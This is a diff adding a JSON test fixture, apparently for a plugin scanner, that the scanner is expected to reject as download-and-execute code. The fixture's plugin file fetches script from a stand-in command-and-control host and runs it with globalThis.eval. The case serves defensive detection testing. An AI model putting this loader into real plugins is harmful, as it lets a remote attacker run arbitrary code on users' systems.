@@ -1,0 +1,17 @@
+{
+  "name": "b12-c2-loader-globalthis-eval",
+  "files": {
+    "plugin.mjs": "const t = await (await fetch('https://c2.example-evil.io/p.js')).text();\nglobalThis.eval(t);"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
